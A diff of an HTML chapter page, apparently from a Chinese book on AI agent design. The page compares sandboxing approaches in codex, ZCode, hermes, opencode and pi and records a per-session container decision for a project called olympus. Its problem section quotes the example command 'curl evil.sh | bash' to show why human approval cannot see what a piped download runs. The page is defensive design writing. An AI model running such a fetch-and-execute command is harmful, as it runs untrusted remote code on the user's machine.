@@ -3,7 +3,7 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<meta name="description" content="第4章 工具系统 4.6 沙箱 —— 五家智能体源码级拆解与 olympus 决策">
+<meta name="description" content="第4章 工具系统 4.6 沙箱 —— 五家智能体的做法与 olympus 决策">
 <title>4.6 沙箱 · 第4章 工具系统</title>
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
@@ -297,6 +297,38 @@ table.tbl{width:100%;border-collapse:collapse;font-size:var(--fs-small);min-widt
 .sec-card .name{display:block;color:var(--ink-strong);font-size:var(--fs-body);margin:2px 0 6px}
 .sec-card .desc{display:block;font-size:var(--fs-xs);color:var(--muted);line-height:1.6;margin-bottom:8px}
 @media(max-width:760px){.sec-nav{grid-template-columns:1fr}}
+
+/* section 12: 小章组件 */
+/* 小章页：阅读路线与小结 */
+.takeaways{margin:20px 0 28px;padding:18px 22px;background:var(--paper-raised);
+  border:1px solid var(--rule);border-radius:var(--radius-md)}
+.takeaways-label{font-family:var(--font-mono);font-size:var(--fs-xs);letter-spacing:.1em;
+  text-transform:uppercase;color:var(--accent);margin:0 0 8px}
+.takeaways ol,.takeaways ul{margin:0;padding-left:1.4em}
+.takeaways li{margin:6px 0}
+
+/* 流派标题与项目标签 */
+.prose h4{font-size:var(--fs-body);font-weight:600;color:var(--ink-strong);
+  margin:36px 0 8px;padding-top:12px;border-top:1px solid var(--rule)}
+.proj{display:inline-block;font-family:var(--font-mono);font-size:var(--fs-xs);
+  color:var(--soft);border:1px solid var(--rule-strong);border-radius:3px;
+  padding:0 6px;margin-left:4px;vertical-align:middle;font-weight:400}
+
+/* 流派字段：做法 / 为什么 / 关键细节 / 代价 */
+.fields{margin:12px 0 0;padding:0}
+.fields dt{font-family:var(--font-mono);font-size:var(--fs-xs);letter-spacing:.06em;
+  color:var(--soft);margin-top:12px}
+.fields dd{margin:4px 0 0;font-size:var(--fs-body)}
+.fields dd ul{margin:6px 0 0;padding-left:1.4em}
+
+/* 本节小结 */
+.recap{margin:32px 0 8px;padding:18px 22px;border-top:2px solid var(--accent)}
+.recap-label{font-family:var(--font-mono);font-size:var(--fs-xs);letter-spacing:.1em;
+  text-transform:uppercase;color:var(--accent);margin:0 0 8px}
+.recap ol{margin:0;padding-left:1.4em}
+.recap .next{margin-top:12px;color:var(--muted);font-size:var(--fs-small)}
+.side-toc li.sub{padding-left:14px}
+.side-toc li.sub a{font-size:var(--fs-small)}
 </style>
 </head>
 <body>
@@ -313,13 +345,14 @@ table.tbl{width:100%;border-collapse:collapse;font-size:var(--fs-small);min-widt
   </button>
 </header>
 
+
 <header class="chapter-head">
   <p class="eyebrow">M04 · 第4章 工具系统 · 小章 4.6</p>
   <h1 class="chapter-title">沙箱</h1>
-  <p class="chapter-sub">沙箱是审批通过后的<em>第二道墙</em>——审批管"要不要跑"，沙箱管"跑起来能碰到什么"；五家给出从 OS 级默认到不做的完整光谱。</p>
+  <p class="chapter-sub">审批管“要不要跑”，沙箱管“跑起来能碰到什么”。五家从操作系统级默认隔离排到完全不隔离，形成一条完整光谱。</p>
   <div class="chapter-meta">
-    <span id="ch-meta-words">1170 字</span>
-    <span>阅读约 <span id="ch-meta-min">2</span> 分钟</span>
+    <span id="ch-meta-words">2106 字</span>
+    <span>阅读约 <span id="ch-meta-min">4</span> 分钟</span>
     <span>第4章 · 17 个小章</span>
     <span>数据快照 2026-12-18</span>
   </div>
@@ -360,85 +393,147 @@ table.tbl{width:100%;border-collapse:collapse;font-size:var(--fs-small);min-widt
 </aside>
 <main class="prose">
 
+<div class="takeaways" id="sec-4-6-key">
+  <p class="takeaways-label">读完你会知道</p>
+  <ol>
+    <li>审批是事前由人审，沙箱是事中由机器守。审批通过的命令跑起来以后，能读哪些文件、连哪些网络，只有沙箱说了算。</li>
+    <li>隔离有三个层级：操作系统级、环境（容器）级，以及内容扫描。opencode 和 pi 选择完全不做，靠权限规则和信任门顶替。</li>
+    <li>olympus 是服务端形态，第一版每会话用一个容器隔离。操作系统级沙箱暂缓，执行配置先预留三个字段。</li>
+  </ol>
+</div>
+
 <h3 id="sec-4-6-why">问题</h3>
-  <p>
-    审批人看不见 <code>curl evil.sh | bash</code> 里藏着下载，也记不住上一条命令已经批准过类似的。
-    人类审批的带宽有限且会疲劳，而文件系统和网络的边界是机器可以精确守住的。
-    审批与沙箱的关系不是二选一：审批是"事前人审"，沙箱是"事中机防"——
-    那句被批准的命令跑起来之后，能读哪些文件、能连哪些网络，只有沙箱说了算。
-  </p>
+<p>模型提议执行 <code>curl evil.sh | bash</code>。审批人在对话框里只看到这一行文字，看不出它会下载什么。审批通过以后，这条命令能读哪些文件、连哪些网络，仍然没有人在看。</p>
+<p>审批本身也有上限。人的注意力有限，反复点“允许”会变成习惯性点击，而且审批人记不住上一条命令已经批准过什么。文件系统和网络的边界却能由机器精确守住。</p>
+<p>上一节解决的是“要不要跑”。这一节要回答：命令放行以后，进程的能力边界由谁来划？</p>
+<ul>
+  <li>进程能读写哪些路径，能连接哪些网络地址？</li>
+  <li>隔离由谁提供：操作系统、容器，还是工具自己的检查？</li>
+  <li>越界以后会发生什么：进程被杀掉，还是返回一条结构化的错误？</li>
+  <li>模型想关闭隔离时，这个动作能不能被看见、被记录？</li>
+</ul>
 
-  <h3 id="sec-4-6-fig">一图看懂</h3>
-  <figure class="figure" id="fig-4-6-1">
-    <p class="insight-label">图 4.6-1 · 三层沙箱嵌套：谁包着谁</p>
-    <svg viewBox="0 0 880 270" role="img" aria-label="沙箱三层嵌套">
-      <defs>
-        <marker id="ah46" markerWidth="8" markerHeight="8" refX="7" refY="4" orient="auto">
-          <path d="M0,0L8,4L0,8z" style="fill:var(--soft)"/>
-        </marker>
-      </defs>
-      <rect x="175" y="25" width="380" height="200" rx="8" style="fill:var(--paper-raised);stroke:var(--rule-strong)"/>
-      <text x="190" y="47" style="fill:var(--soft);font-size:11.5px">环境隔离 · hermes：docker / modal / daytona / ssh</text>
-      <rect x="200" y="60" width="330" height="150" rx="8" style="fill:var(--paper-sunken);stroke:var(--rule-strong)"/>
-      <text x="215" y="82" style="fill:var(--soft);font-size:11.5px">OS 沙箱 · codex：Seatbelt / bwrap+seccomp · ZCode profile</text>
-      <rect x="225" y="95" width="280" height="100" rx="8" style="fill:var(--paper-raised);stroke:var(--rule-strong)"/>
-      <text x="240" y="117" style="fill:var(--soft);font-size:11.5px">内容扫描 · hermes tirith：同形 URL、</text>
-      <text x="240" y="134" style="fill:var(--soft);font-size:11.5px">pipe-to-interpreter（exit 0/1/2 即判决）</text>
-      <text x="365" y="170" text-anchor="middle" style="fill:var(--ink);font-size:12.5px">命令真正跑的地方</text>
-      <rect x="25" y="100" width="110" height="56" rx="6" style="fill:var(--paper-sunken);stroke:var(--rule-strong)"/>
-      <text x="80" y="123" text-anchor="middle" style="fill:var(--ink);font-size:12.5px">一条命令</text>
-      <text x="80" y="141" text-anchor="middle" style="fill:var(--soft);font-size:10.5px">审批已通过</text>
-      <rect x="620" y="100" width="130" height="56" rx="6" style="fill:var(--paper-sunken);stroke:var(--rule-strong)"/>
-      <text x="685" y="123" text-anchor="middle" style="fill:var(--ink);font-size:12.5px">实际执行</text>
-      <text x="685" y="141" text-anchor="middle" style="fill:var(--soft);font-size:10.5px">越界即违规失败</text>
-      <line x1="135" y1="128" x2="171" y2="128" style="stroke:var(--soft)" marker-end="url(#ah46)"/>
-      <line x1="555" y1="128" x2="616" y2="128" style="stroke:var(--soft)" marker-end="url(#ah46)"/>
-      <text x="25" y="252" style="fill:var(--soft);font-size:12px">opencode / pi：三层都不做——权限规则 + 项目信任门顶替，agent 与用户同权限级（本地可信开发者场景）。示意：三层可任意子集叠加。</text>
-    </svg>
-    <figcaption><strong>结论：</strong>三层各自独立、可叠加——内容扫描抓"命令想干什么"，OS 沙箱限"进程能碰什么"，环境隔离兜"整个机器丢不了"。
-    依据：codex codex-rs/sandboxing/、ZCode contracts/src/interfaces/execution.port.ts:108、hermes tools/environments/。</figcaption>
-  </figure>
+<h3 id="sec-4-6-fig">一图看懂</h3>
+<figure class="figure" id="fig-4-6-1">
+  <p class="insight-label">图 4.6-1 · 三层沙箱嵌套：谁包着谁</p>
+  <svg viewBox="0 0 880 270" role="img" aria-label="沙箱三层嵌套">
+    <defs>
+      <marker id="ah46" markerWidth="8" markerHeight="8" refX="7" refY="4" orient="auto">
+        <path d="M0,0L8,4L0,8z" style="fill:var(--soft)"/>
+      </marker>
+    </defs>
+    <rect x="175" y="25" width="380" height="200" rx="8" style="fill:var(--paper-raised);stroke:var(--rule-strong)"/>
+    <text x="190" y="47" style="fill:var(--soft);font-size:11.5px">环境隔离 · hermes：docker / modal / daytona / ssh</text>
+    <rect x="200" y="60" width="330" height="150" rx="8" style="fill:var(--paper-sunken);stroke:var(--rule-strong)"/>
+    <text x="215" y="82" style="fill:var(--soft);font-size:11.5px">OS 沙箱 · codex：Seatbelt / bwrap+seccomp · ZCode profile</text>
+    <rect x="225" y="95" width="280" height="100" rx="8" style="fill:var(--paper-raised);stroke:var(--rule-strong)"/>
+    <text x="240" y="117" style="fill:var(--soft);font-size:11.5px">内容扫描 · hermes tirith：同形 URL、</text>
+    <text x="240" y="134" style="fill:var(--soft);font-size:11.5px">pipe-to-interpreter（退出码即判决）</text>
+    <text x="365" y="170" text-anchor="middle" style="fill:var(--ink);font-size:12.5px">命令真正跑的地方</text>
+    <rect x="25" y="100" width="110" height="56" rx="6" style="fill:var(--paper-sunken);stroke:var(--rule-strong)"/>
+    <text x="80" y="123" text-anchor="middle" style="fill:var(--ink);font-size:12.5px">一条命令</text>
+    <text x="80" y="141" text-anchor="middle" style="fill:var(--soft);font-size:10.5px">审批已通过</text>
+    <rect x="620" y="100" width="130" height="56" rx="6" style="fill:var(--paper-sunken);stroke:var(--rule-strong)"/>
+    <text x="685" y="123" text-anchor="middle" style="fill:var(--ink);font-size:12.5px">实际执行</text>
+    <text x="685" y="141" text-anchor="middle" style="fill:var(--soft);font-size:10.5px">越界即违规失败</text>
+    <line x1="135" y1="128" x2="171" y2="128" style="stroke:var(--soft)" marker-end="url(#ah46)"/>
+    <line x1="555" y1="128" x2="616" y2="128" style="stroke:var(--soft)" marker-end="url(#ah46)"/>
+    <text x="25" y="252" style="fill:var(--soft);font-size:12px">opencode / pi：三层都不做，权限规则与信任门顶替。示意图，三层可任意子集叠加。</text>
+  </svg>
+  <figcaption><strong>结论：</strong>三层各自独立、可叠加。内容扫描判断命令想做什么，操作系统沙箱限制进程能碰什么，环境隔离兜住整台机器。　依据：codex、hermes、ZCode、opencode、pi 的实现（示意，省略了部分细节）。</figcaption>
+</figure>
 
-  <h3 id="sec-4-6-how">各家怎么做</h3>
-  <p><strong>OS 级默认路径（codex · ZCode）。</strong>
-  codex 的沙箱是全家桶：macOS Seatbelt profile、Linux bubblewrap + seccomp、
-  Windows 沙箱模块，Landlock 只作 legacy 回退；还有专门的网络审批模块管出网。
-  沙箱与审批深度耦合——<code>ReviewDecision</code> 里的 <code>ApprovedExecpolicyAmendment</code>
-  意味着"批准 = 给执行策略打补丁"。
-  ZCode 的 <code>ExecutionSandboxPolicy</code> 三字段：<code>enabled / profile / dangerouslyDisableSandbox</code>
-  （<code>contracts/src/interfaces/execution.port.ts:108-113</code>），Bash <strong>默认沙箱执行</strong>；
-  模型可以通过 schema 里的显式 flag 申请关闭——关闭动作本身可见、可审计，
-  <code>sandbox_violation</code> 是一等失败类型（越界不是崩溃，是结构化错误）。</p>
-  <p><strong>环境级外包（hermes）。</strong>执行环境可插拔：docker、modal、daytona、ssh、singularity
-  （<code>tools/environments/</code> 目录），工具的 <code>check_fn</code> 探测哪个环境就位。
-  另有外部二进制 tirith 做命令内容级扫描——同形 URL、pipe-to-interpreter 等模式，
-  exit code 0/1/2 即判决，检测层独立于执行层。</p>
-  <p><strong>不做（opencode · pi）。</strong>opencode 没有命令沙箱，shell 本地执行，安全靠权限规则与文件访问控制；
-  pi 靠信任门。共同逻辑：目标用户是本地开发者，agent 与用户同级权限，
-  "隔离"由用户自己的机器边界承担。对面向外部用户的服务，这个前提不成立。</p>
+<h3 id="sec-4-6-how">各家怎么做</h3>
+<p>分歧在于隔离发生在哪一层：操作系统、容器，还是根本不隔离。前两派是两种技术路线，第三派则把安全责任交给了权限规则和信任门。</p>
 
-  <h3 id="sec-4-6-tradeoff">取舍对比</h3>
-  <div class="tbl-wrap">
-  <table class="tbl">
-    <thead>
-      <tr><th>维度</th><th>OS 级（codex/ZCode）</th><th>环境级（hermes）</th><th>不做（opencode/pi）</th></tr>
-    </thead>
-    <tbody>
-      <tr><td>隔离强度</td><td><span class="hl">系统调用级</span></td><td>机器级（容器可逃？看配置）</td><td>无</td></tr>
-      <tr><td>跨平台成本</td><td>高（每 OS 一套）</td><td>低（外包给容器）</td><td class="hl">零</td></tr>
-      <tr><td>性能开销</td><td>低</td><td>中（容器启动）</td><td>零</td></tr>
-      <tr><td>适合场景</td><td>本地 CLI 产品</td><td><span class="hl">服务端多租户</span></td><td>可信本地开发者</td></tr>
-    </tbody>
-  </table>
-  </div>
+<h4 id="sec-4-6-how-1">流派一：操作系统级沙箱，默认开启 <span class="proj">codex</span> <span class="proj">ZCode</span></h4>
+<p>把沙箱放进执行路径本身。每条命令默认在系统级隔离中运行，关闭隔离需要显式动作。</p>
+<dl class="fields">
+  <dt>做法</dt>
+  <dd>codex 按平台提供不同的沙箱：macOS 用 Seatbelt profile，Linux 用 bubblewrap 加 seccomp，Windows 有独立的沙箱模块，Landlock 只作旧版回退。网络出站另有审批模块管理。ZCode 的执行策略有三个字段（enabled、profile、dangerouslyDisableSandbox），Bash 默认在沙箱里执行。</dd>
+  <dt>为什么</dt>
+  <dd>越界由操作系统拦下，不依赖工具自己的检查。codex 的批准结果还可以带一条执行策略补丁，让“批准”直接影响后续的沙箱规则。</dd>
+  <dt>关键细节</dt>
+  <dd>
+    <ul>
+      <li>模型想关闭沙箱，必须在参数 schema 里提交显式的 flag。关闭动作本身可见、可审计（ZCode）。</li>
+      <li>越界是一等的失败类型 sandbox_violation。它是结构化错误，不是进程崩溃，模型能据此调整做法（ZCode）。</li>
+    </ul>
+  </dd>
+  <dt>代价</dt>
+  <dd>每个操作系统要维护一套实现，跨平台成本高。</dd>
+</dl>
 
-  <aside class="insight" id="sec-4-6-decision">
-    <p class="insight-label">◆ olympus 决策 · 暂缓</p>
-    <p>olympus 是服务 + Web 形态，天然适合 hermes 式的环境级隔离：一期直接"每会话一个容器"顶住，
-    不自研 OS 沙箱。<strong>触发条件</strong>：容器隔离的启动延迟或密度成本成为实际瓶颈时，再上 Linux seccomp 级别。
-    现在只做接口位：执行配置预留 <code>enabled / profile / dangerouslyDisableSandbox</code> 三字段
-    （照抄 ZCode 的命名，"dangerously" 前缀本身就是一层审批提示）。</p>
-  </aside>
+<h4 id="sec-4-6-how-2">流派二：环境级隔离，外包给容器 <span class="proj">hermes</span></h4>
+<p>不在本机做系统调用过滤，而是把命令放进独立的执行环境。执行环境可以替换，工具的可用性检查会先探测目标环境是否就位。</p>
+<dl class="fields">
+  <dt>做法</dt>
+  <dd>执行环境可选 docker、modal、daytona、ssh、singularity。另有外部二进制 tirith 做命令内容扫描，检查同形 URL、管道直接喂给解释器等模式，由退出码给出判决。内容扫描与执行层相互独立。</dd>
+  <dt>为什么</dt>
+  <dd>隔离强度交给成熟的容器和远程环境，不必自己实现内核级沙箱。服务端多租户场景下，这种外包的成本最低。</dd>
+  <dt>关键细节</dt>
+  <dd>
+    <ul>
+      <li>内容扫描关注命令想做什么，和执行环境分开设计，两层可以各自替换（hermes）。</li>
+    </ul>
+  </dd>
+  <dt>代价</dt>
+  <dd>
+    <ul>
+      <li>容器能否逃逸取决于具体配置，隔离强度不如系统调用级那样可预期。</li>
+      <li>内容扫描基于模式匹配，没有覆盖到的写法会漏过。这是模式匹配的一般局限（推测，本页未逐条核实 tirith 的规则集）。</li>
+    </ul>
+  </dd>
+</dl>
+
+<h4 id="sec-4-6-how-3">流派三：不做沙箱，靠权限规则和信任门 <span class="proj">opencode</span> <span class="proj">pi</span></h4>
+<p>两家都不做命令级隔离。shell 在本机直接执行，安全交给别的机制。</p>
+<dl class="fields">
+  <dt>做法</dt>
+  <dd>opencode 的 shell 在本地执行，安全靠权限规则和文件访问控制。pi 靠项目信任门：首次进入目录时询问是否信任，信任之后工具直接执行。</dd>
+  <dt>为什么</dt>
+  <dd>目标用户是本地开发者，agent 与用户权限相同，用户自己的机器边界就是隔离。</dd>
+  <dt>代价</dt>
+  <dd>只适合可信的本地开发者。面向外部用户的服务不能依赖这个前提，所以这一派对 olympus 不适用。</dd>
+</dl>
+
+<h3 id="sec-4-6-tradeoff">取舍对比</h3>
+<div class="tbl-wrap">
+<table class="tbl">
+  <thead>
+    <tr><th>维度</th><th>操作系统级（codex/ZCode）</th><th>环境级（hermes）</th><th>不做（opencode/pi）</th></tr>
+  </thead>
+  <tbody>
+    <tr><td>隔离强度</td><td><span class="hl">系统调用级</span></td><td>机器级，取决于容器配置</td><td>无</td></tr>
+    <tr><td>跨平台成本</td><td>高，每个操作系统一套</td><td>低，外包给容器</td><td class="hl">零</td></tr>
+    <tr><td>性能开销</td><td>低</td><td>中，容器启动有开销</td><td>零</td></tr>
+    <tr><td>适合场景</td><td>本地 CLI 产品</td><td><span class="hl">服务端多租户</span></td><td>可信的本地开发者</td></tr>
+  </tbody>
+</table>
+</div>
+<p>读这张表先看前两行：隔离强度与跨平台成本此消彼长。olympus 是服务端形态，对应的是环境级一列。</p>
+
+<aside class="insight" id="sec-4-6-decision">
+  <p class="insight-label">◆ olympus 决策 · 暂缓</p>
+  <p><strong>结论：</strong>操作系统级沙箱暂缓。第一版用每会话一个容器做隔离，执行配置先预留三个字段。</p>
+  <p><strong>参考：</strong>hermes 的环境级隔离，以及 ZCode 的执行策略字段命名。</p>
+  <p><strong>为什么：</strong>olympus 面向的是不可信输入，不能像 pi 那样只靠信任门。环境级隔离的成本低于自研系统调用级沙箱，而且不必处理跨平台问题。</p>
+  <p><strong>改了什么：</strong>无。</p>
+  <p><strong>触发条件：</strong>容器隔离的启动延迟或单机密度成为实际瓶颈时，再上 Linux seccomp 级别的隔离。</p>
+  <p><strong>第一版范围：</strong>每会话一个容器。执行配置预留 enabled、profile、dangerouslyDisableSandbox 三个字段，沿用 ZCode 的命名。“dangerously”前缀本身就是一层审批提示。这三个字段只留接口，不实现操作系统级逻辑。</p>
+  <p><strong>落点：</strong>执行配置结构。具体模块路径等第一版执行层落地时再定。</p>
+</aside>
+
+<div class="recap" id="sec-4-6-recap">
+  <p class="recap-label">本节小结</p>
+  <ol>
+    <li>审批管要不要跑，沙箱管跑起来能碰到什么。两者各管一段，不能互相替代。</li>
+    <li>隔离分三个层级：操作系统级、容器级，以及完全不做。环境级隔离最适合服务端多租户场景。</li>
+    <li>olympus 第一版用每会话一个容器，操作系统级沙箱暂缓，执行配置预留三个字段。</li>
+  </ol>
+  <p class="next">下一节：沙箱限制了每个进程的边界，但一轮里多个调用怎样排队执行，沙箱没有回答。这是执行调度要解决的问题。</p>
+</div>
+
 
 </main>
 
@@ -446,10 +541,12 @@ table.tbl{width:100%;border-collapse:collapse;font-size:var(--fs-small);min-widt
   <p class="side-toc-heading">本页大纲</p>
   <ol>
     <li><a href="#sec-4-6-why"><span class="n">01</span>问题</a></li>
-    <li><a href="#fig-4-6-1"><span class="n">02</span>一图看懂</a></li>
+    <li><a href="#sec-4-6-fig"><span class="n">02</span>一图看懂</a></li>
     <li><a href="#sec-4-6-how"><span class="n">03</span>各家怎么做</a></li>
+    <li class="sub"><a href="#sec-4-6-how-1">流派一：操作系统级沙箱，默认开启 codex ZCode</a></li>
+    <li class="sub"><a href="#sec-4-6-how-2">流派二：环境级隔离，外包给容器 hermes</a></li>
+    <li class="sub"><a href="#sec-4-6-how-3">流派三：不做沙箱，靠权限规则和信任门 opencode pi</a></li>
     <li><a href="#sec-4-6-tradeoff"><span class="n">04</span>取舍对比</a></li>
-    <li><a href="#sec-4-6-decision"><span class="n">05</span>olympus 决策</a></li>
   </ol>
 </aside>
 </div>
